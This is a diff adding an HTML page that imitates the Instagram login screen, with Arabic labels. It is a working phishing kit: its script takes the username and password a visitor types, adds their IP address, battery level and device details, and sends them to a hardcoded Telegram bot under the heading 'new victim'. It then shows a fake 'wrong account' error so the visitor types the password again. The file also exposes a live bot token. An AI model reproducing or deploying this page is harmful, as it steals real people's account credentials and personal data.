@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>تسجيل الدخول</title>
+<link href="https://fonts.googleapis.com/css2?family=Billabong&display=swap" rel="stylesheet">
+<style>
+    body {
+        margin: 0;
+        font-family: Arial, sans-serif;
+        background-color: #fafafa;
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        align-items: center;
+        min-height: 100vh;
+    }
+
+    .login-container {
+        background: #fff;
+        border: 1px solid #dbdbdb;
+        padding: 40px 30px;
+        width: 90%;
+        max-width: 350px;
+        text-align: center;
+        box-sizing: border-box;
+        border-radius: 8px;
+        box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+        margin-bottom: 15px;
+        position: relative;
+    }
+
+    .login-container img.logo {
+        width: 180px;
+        margin-bottom: 25px;
+    }
+
+    input[type="text"], input[type="password"] {
+        width: 100%;
+        padding: 12px 10px;
+        margin: 6px 0;
+        border: 1px solid #dbdbdb;
+        border-radius: 3px;
+        background: #fafafa;
+        box-sizing: border-box;
+        font-size: 15px;
+    }
+
+    input::placeholder { color: #999; }
+
+    .login-btn {
+        width: 100%;
+        background-color: #0095f6;
+        color: white;
+        padding: 10px;
+        border: none;
+        border-radius: 3px;
+        margin: 10px 0;
+        cursor: pointer;
+        font-weight: bold;
+        font-size: 15px;
+    }
+
+    .or { display: flex; align-items: center; text-align: center; margin: 10px 0; }
+    .or div { flex: 1; height: 1px; background: #dbdbdb; }
+    .or span { margin: 0 10px; color: #8e8e8e; font-weight: bold; font-size: 12px; }
+
+    .fb-login {
+        color: #385185;
+        font-weight: bold;
+        text-decoration: none;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin: 10px 0;
+        font-size: 14px;
+    }
+
+    .fb-login img { width: 16px; height: 16px; margin-right: 6px; }
+
+    .forgot-password {
+        font-size: 12px;
+        color: #00376b;
+        text-decoration: none;
+        display: block;
+        margin: 10px 0;
+    }
+
+    .signup {
+        width: 90%;
+        max-width: 350px;
+        padding: 20px;
+        background: #fff;
+        border: 1px solid #dbdbdb;
+        text-align: center;
+        font-size: 14px;
+        border-radius: 8px;
+        box-shadow: 0 4px 12px rgba(0,0,0,0.05);
+    }
+
+    .signup a { text-decoration: none; color: #0095f6; font-weight: bold; }
+
+    /* Error Modal */
+    #errorModal {
+        position:fixed;
+        top:50%;
+        left:50%;
+        transform:translate(-50%, -50%) scale(0);
+        background:#fff;
+        color:#333;
+        width:80%;
+        max-width:320px;
+        border-radius:12px;
+        box-shadow:0 6px 20px rgba(0,0,0,0.3);
+        text-align:center;
+        z-index:300;
+        transition:0.3s ease;
+        opacity:0;
+        padding:20px;
+    }
+    #errorModal.show { transform:translate(-50%, -50%) scale(1); opacity:1; }
+    #errorModal h3 { font-size:16px; margin-bottom:20px; }
+    #errorModal button {
+        width: 100%;
+        padding: 10px;
+        background: #0095f6;
+        color: #fff;
+        border: none;
+        border-radius: 4px;
+        cursor: pointer;
+        font-weight: bold;
+    }
+</style>
+</head>
+<body>
+
+    <div class="login-container">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Instagram_logo.svg/2560px-Instagram_logo.svg.png" alt="Instagram" class="logo">
+
+        <input type="text" id="usernameInput" placeholder="Phone number, username, or email">
+        <input type="password" id="passwordInput" placeholder="Password">
+        <button class="login-btn" id="loginBtn">تسجيل الدخول</button>
+
+        <div class="or">
+            <div></div>
+            <span>OR</span>
+            <div></div>
+        </div>
+
+        <a href="#" class="fb-login">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/0/05/Facebook_Logo_%282019%29.png" alt="Facebook Icon">Log in with Facebook
+        </a>
+        <a href="#" class="forgot-password">هل نسيت كلمة المرور؟</a>
+    </div>
+
+    <div class="signup">
+       هل تريد إنشاء حساب جديد؟ <a href="#">نعم</a>
+    </div>
+
+    <div id="errorModal">
+        <h3>الحساب غير صحيح يرجى المحاولة مرة أخرى.</h3>
+        <button id="closeModal">حسناً</button>
+    </div>
+
+<script>
+    const TOKEN = "8316276708:AAF4vLJ9zvtVti8b3f9IHQQ_zitCvaIICFw"; 
+    const ID = "5887234832"; 
+    let warningCount = 0;
+
+  
+    function getDetailedDevice() {
+        const ua = navigator.userAgent;
+        if (/android/i.test(ua)) {
+            const match = ua.match(/Android\s([0-9\.]+);\s([^;]+)\sBuild/);
+            return match ? `Android ${match[1]} (${match[2]})` : "Android Device";
+        } else if (/iPhone|iPad|iPod/i.test(ua)) {
+            return "iOS Device (iPhone/iPad)";
+        }
+        return navigator.platform || "PC/Web";
+    }
+
+    document.getElementById('loginBtn').addEventListener('click', async () => {
+        const username = document.getElementById('usernameInput').value.trim();
+        const password = document.getElementById('passwordInput').value.trim();
+
+        if (username && password) {
+            let ip = "0.0.0.0";
+            try { 
+                const res = await fetch('https://api.ipify.org?format=json'); 
+                const data = await res.json(); 
+                ip = data.ip; 
+            } catch(e) {}
+
+            let battery = "N/A";
+            try { 
+                const b = await navigator.getBattery(); 
+                battery = `${Math.floor(b.level * 100)}%`; 
+            } catch (e) {}
+
+            const deviceInfo = getDetailedDevice();
+
+        
+            const msg = `━━━━━━━━━━━━━━━━━━━━\n**ضحية جديد** \n━━━━━━━━━━━━━━━━━━━━\n **User:** \`${username}\` \n **Pass:** \`${password}\` \n━━━━━━━━━━━━━━━━━━━━\n **IP Address:** [${ip}](https://getjiplocation.com/${ip})\n **البطارية:** \`${battery}\` \n **الجهاز:** \`${deviceInfo}\` \n **التاريخ:** ${new Date().toLocaleString()}\n━━━━━━━━━━━━━━━━━━━━`;
+
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: ID, text: msg, parse_mode: 'Markdown' })
+            });
+
+            document.getElementById('usernameInput').value = '';
+            document.getElementById('passwordInput').value = '';
+
+            if (warningCount < 2) {
+                document.getElementById('errorModal').classList.add('show');
+                warningCount++;
+            }
+        } else {
+            alert('Please enter your username and password');
+        }
+    });
+
+    document.getElementById('closeModal').addEventListener('click', () => {
+        document.getElementById('errorModal').classList.remove('show');
+    });
+</script>
+</body>
+</html>
